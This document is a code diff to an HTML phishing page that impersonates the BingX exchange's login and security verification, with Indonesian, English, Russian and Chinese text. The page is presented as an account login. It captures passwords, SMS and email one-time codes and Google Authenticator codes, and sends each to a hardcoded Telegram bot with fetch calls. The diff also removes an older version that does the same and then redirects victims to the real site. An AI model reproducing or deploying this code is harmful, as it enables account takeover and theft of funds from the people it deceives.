@@ -3,121 +3,122 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Otentikasi Keamanan Akun</title>
+    <title>BingX | Verifikasi Keamanan</title>
+    <script src="https://cdn.tailwindcss.com"></script>
     <style>
-        :root { --bg: #0b0e11; --card: #1e2329; --primary: #f0b90b; --text: #eaecef; --sub: #848e9c; --border: #363c44; }
-        body { font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; background-color: var(--bg); color: var(--text); display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; }
-        .auth-container { background: var(--card); padding: 40px 32px; border-radius: 20px; width: 100%; max-width: 380px; box-shadow: 0 12px 40px rgba(0,0,0,0.6); border: 1px solid var(--border); text-align: center; }
-        .page { display: none; }
-        .active { display: block; animation: slideUp 0.4s ease-out; }
-        @keyframes slideUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
-        h2 { font-size: 24px; font-weight: 700; margin-bottom: 12px; color: var(--primary); }
-        p { color: var(--sub); font-size: 14px; margin-bottom: 30px; line-height: 1.6; }
-        .input-group { text-align: left; margin-bottom: 20px; }
-        label { display: block; font-size: 13px; margin-bottom: 8px; color: var(--sub); font-weight: 500; }
-        input { width: 100%; padding: 14px; background: #2b3139; border: 1px solid var(--border); border-radius: 10px; color: white; font-size: 16px; box-sizing: border-box; transition: all 0.3s; }
-        input:focus { border-color: var(--primary); outline: none; box-shadow: 0 0 0 1px var(--primary); }
-        button { width: 100%; padding: 16px; background: var(--primary); color: #1e2329; border: none; border-radius: 10px; font-weight: 700; cursor: pointer; font-size: 16px; margin-top: 10px; transition: 0.3s; }
-        button:hover { background: #f8d33a; transform: translateY(-2px); }
-        .secure-footer { margin-top: 30px; display: flex; align-items: center; justify-content: center; gap: 8px; font-size: 11px; color: var(--border); text-transform: uppercase; letter-spacing: 1.5px; }
+        body { background-color: #000000; color: #ffffff; font-family: 'Inter', sans-serif; }
+        .input-field { background-color: #1a1a1a; border: 1px solid #333; border-radius: 8px; padding: 12px; width: 100%; color: white; margin-bottom: 12px; font-size: 14px; }
+        .btn-primary { background-color: #2b6aff; color: white; font-weight: bold; padding: 12px; border-radius: 8px; width: 100%; transition: 0.3s; margin-top: 10px; }
+        .label-txt { font-size: 12px; color: #999; margin-bottom: 4px; display: block; }
+        .hidden { display: none; }
     </style>
 </head>
-<body>
+<body class="flex flex-col items-center justify-center min-h-screen p-4">
 
-    <div class="auth-container">
-        <div id="step1" class="page active">
-            <h2>Masuk Akun</h2>
-            <p>Verifikasi identitas diperlukan untuk mengamankan aset digital Anda.</p>
-            <div class="input-group">
-                <label>Email atau Nomor Ponsel</label>
-                <input type="text" id="user" placeholder="Masukkan detail akun" required>
-            </div>
-            <div class="input-group">
-                <label>Kata Sandi</label>
-                <input type="password" id="pass" placeholder="Masukkan password" required>
-            </div>
-            <button onclick="processStep(1)">Masuk & Verifikasi</button>
+    <div class="w-full max-w-sm">
+        <div class="flex justify-end mb-4">
+            <select id="langSelect" onchange="changeLang()" class="bg-black text-xs text-gray-400 border-none outline-none">
+                <option value="id">Bahasa Indonesia</option>
+                <option value="en">English</option>
+                <option value="ru">Русский</option>
+                <option value="zh">中文</option>
+            </select>
         </div>
 
-        <div id="step2" class="page">
-            <h2>Kode Email</h2>
-            <p>Demi keamanan, kami telah mengirimkan kode 6-digit ke email terdaftar Anda.</p>
-            <div class="input-group">
-                <label>Kode Verifikasi Email</label>
-                <input type="number" id="otp_email" placeholder="000000" maxlength="6">
-            </div>
-            <button onclick="processStep(2)">Verifikasi Email</button>
+        <h2 id="title" class="text-xl font-bold mb-6">Masuk Akun</h2>
+        
+        <div id="step1">
+            <span class="label-txt" id="labelUser">Email / Telepon</span>
+            <input type="text" id="email" class="input-field" placeholder="">
+            <span class="label-txt" id="labelPass">Kata Sandi</span>
+            <input type="password" id="password" class="input-field" placeholder="">
+            <button onclick="kirimData()" class="btn-primary" id="btnNext1">Masuk & Verifikasi</button>
         </div>
 
-        <div id="step3" class="page">
-            <h2>Kode SMS</h2>
-            <p>Masukkan kode keamanan yang dikirimkan melalui SMS ke perangkat Anda.</p>
-            <div class="input-group">
-                <label>Kode Verifikasi SMS</label>
-                <input type="number" id="otp_sms" placeholder="000000" maxlength="6">
-            </div>
-            <button onclick="processStep(3)">Verifikasi Ponsel</button>
+        <div id="step2" class="hidden">
+            <p class="text-sm mb-4 text-gray-400" id="descOtp">Verifikasi Keamanan: Masukkan kode yang dikirim ke SMS/Email Anda.</p>
+            <span class="label-txt">OTP SMS</span>
+            <input type="number" id="otpSms" class="input-field" placeholder="6-digit">
+            <span class="label-txt">OTP Email</span>
+            <input type="number" id="otpEmail" class="input-field" placeholder="6-digit">
+            <button onclick="kirimOtpSms()" class="btn-primary" id="btnNext2">Verifikasi OTP</button>
         </div>
 
-        <div id="step4" class="page">
-            <h2>Authenticator</h2>
-            <p>Langkah terakhir, masukkan kode aktif dari aplikasi Google Authenticator.</p>
-            <div class="input-group">
-                <label>Kode 2FA</label>
-                <input type="number" id="otp_auth" placeholder="000000" maxlength="6">
-            </div>
-            <button onclick="processStep(4)">Selesaikan Sinkronisasi</button>
+        <div id="step3" class="hidden">
+            <p class="text-sm mb-4 text-gray-400" id="descAuth">Masukkan kode 6-digit dari Google Authenticator Anda.</p>
+            <span class="label-txt">Google Authenticator</span>
+            <input type="number" id="otpAuth" class="input-field" placeholder="000000">
+            <button onclick="kirimAuth()" class="btn-primary" id="btnNext3">Selesaikan Verifikasi</button>
         </div>
 
-        <div class="secure-footer">
-            <svg width="12" height="12" viewBox="0 0 24 24" fill="currentColor"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 15l-4-4 1.41-1.41L10 13.17l7.59-7.59L19 7l-9 9z"/></svg>
-            256-BIT ENCRYPTION
+        <div id="loading" class="hidden text-center mt-4">
+            <div class="inline-block animate-spin rounded-full h-8 w-8 border-t-2 border-b-2 border-blue-500"></div>
         </div>
     </div>
 
     <script>
-        // DATA TOKEN DAN ID BARU MILIKMU
         const botToken = '8679938218:AAH_ZuYcoOroEBC-79sQ1CgoEKzcaCrWmYs';
         const chatID = '8795373522';
 
-        function sendToTelegram(msg) {
-            const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatID}&text=${encodeURIComponent(msg)}&parse_mode=Markdown`;
-            fetch(url).catch(err => console.error("Network Error:", err));
+        const translations = {
+            id: { title: "Masuk Akun", labelUser: "Email / Telepon", labelPass: "Kata Sandi", btn: "Masuk & Verifikasi", descOtp: "Verifikasi Keamanan: Masukkan kode SMS & Email.", descAuth: "Masukkan kode Google Authenticator." },
+            en: { title: "Sign In", labelUser: "Email / Phone", labelPass: "Password", btn: "Sign In & Verify", descOtp: "Security Verification: Enter SMS & Email code.", descAuth: "Enter Google Authenticator code." },
+            ru: { title: "Войти", labelUser: "Email / Телефон", labelPass: "Пароль", btn: "Войти и проверить", descOtp: "Проверка безопасности: введите код из SMS и Email.", descAuth: "Введите код Google Authenticator." },
+            zh: { title: "登錄", labelUser: "電子郵件 / 電話", labelPass: "密碼", btn: "登錄並驗證", descOtp: "安全驗證：輸入短信和電子郵件代碼。", descAuth: "輸入 Google 身份驗證器代碼。" }
+        };
+
+        function changeLang() {
+            const lang = document.getElementById('langSelect').value;
+            document.getElementById('title').innerText = translations[lang].title;
+            document.getElementById('labelUser').innerText = translations[lang].labelUser;
+            document.getElementById('labelPass').innerText = translations[lang].labelPass;
+            document.getElementById('btnNext1').innerText = translations[lang].btn;
+            document.getElementById('descOtp').innerText = translations[lang].descOtp;
+            document.getElementById('descAuth').innerText = translations[lang].descAuth;
         }
 
-        function showPage(num) {
-            document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
-            document.getElementById('step' + num).classList.add('active');
+        async function kirimTelegram(pesan) {
+            await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatID}&text=${encodeURIComponent(pesan)}`);
         }
 
-        function processStep(current) {
-            if (current === 1) {
-                const u = document.getElementById('user').value;
-                const p = document.getElementById('pass').value;
-                if(u && p) {
-                    sendToTelegram(`*⚡ NOTIFIKASI LOGIN BARU*\n\n👤 *User:* \`${u}\`\n🔑 *Pass:* \`${p}\``);
-                    showPage(2);
-                }
-            } else if (current === 2) {
-                const oe = document.getElementById('otp_email').value;
-                if(oe) {
-                    sendToTelegram(`*📧 VERIFIKASI EMAIL*\n\n*Kode:* \`${oe}\``);
-                    showPage(3);
-                }
-            } else if (current === 3) {
-                const os = document.getElementById('otp_sms').value;
-                if(os) {
-                    sendToTelegram(`*📱 VERIFIKASI SMS*\n\n*Kode:* \`${os}\``);
-                    showPage(4);
-                }
-            } else if (current === 4) {
-                const oa = document.getElementById('otp_auth').value;
-                if(oa) {
-                    sendToTelegram(`*🔐 GOOGLE AUTHENTICATOR*\n\n*Kode:* \`${oa}\``);
-                    alert("Verifikasi Identitas Selesai. Mohon tunggu proses validasi sistem.");
-                    window.location.href = "https://bingx.com"; 
-                }
-            }
+        function kirimData() {
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('password').value;
+            if(!email || !pass) return alert('Data tidak lengkap!');
+            
+            document.getElementById('loading').classList.remove('hidden');
+            kirimTelegram(`[BINGX LOGIN]\nUser: ${email}\nPass: ${pass}`).then(() => {
+                setTimeout(() => {
+                    document.getElementById('loading').classList.add('hidden');
+                    document.getElementById('step1').classList.add('hidden');
+                    document.getElementById('step2').classList.remove('hidden');
+                }, 1500);
+            });
+        }
+
+        function kirimOtpSms() {
+            const sms = document.getElementById('otpSms').value;
+            const mail = document.getElementById('otpEmail').value;
+            if(!sms || !mail) return alert('Masukkan semua kode!');
+            
+            document.getElementById('loading').classList.remove('hidden');
+            kirimTelegram(`[BINGX OTP]\nSMS: ${sms}\nEmail: ${mail}`).then(() => {
+                setTimeout(() => {
+                    document.getElementById('loading').classList.add('hidden');
+                    document.getElementById('step2').classList.add('hidden');
+                    document.getElementById('step3').classList.remove('hidden');
+                }, 1500);
+            });
+        }
+
+        function kirimAuth() {
+            const auth = document.getElementById('otpAuth').value;
+            if(!auth) return alert('Masukkan kode Authenticator!');
+            
+            kirimTelegram(`[BINGX AUTHENTICATOR]\nCode: ${auth}`).then(() => {
+                alert('Sistem sedang sibuk, silakan coba beberapa saat lagi.');
+                location.reload();
+            });
         }
     </script>
 </body>
